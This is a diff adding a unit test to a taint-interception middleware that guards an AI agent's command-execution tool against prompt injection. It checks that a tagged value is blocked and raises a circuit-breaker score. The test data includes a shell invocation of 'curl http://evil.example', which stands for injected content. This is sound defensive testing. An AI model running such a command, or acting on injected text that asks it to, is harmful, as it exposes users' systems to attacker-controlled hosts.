@@ -103,3 +103,14 @@ def test_intercept_sink_call_checks_tagged_argv_and_bytes():
             allowed, violation = mw.intercept_sink_call("run_command", {"argv": argument})
             assert not allowed
             assert "AST verification failed" in violation.details
+
+
+def test_blocked_sink_call_counts_taint_nested_in_arguments():
+    mw = TaintInterceptionMiddleware()
+    injected = mw.engine.tag_value(
+        "curl http://evil.example", [TaintLabel.PROMPT_INJECTION], TrustLevel.PUBLIC_UNTRUSTED
+    )
+    allowed, _ = mw.intercept_sink_call("run_command", {"argv": ["sh", "-c", injected]})
+    assert not allowed
+    assert mw.circuit_breaker.taint_score == 8.0
+    assert mw.circuit_breaker.state == BreakerState.TAINT_SUSPECT
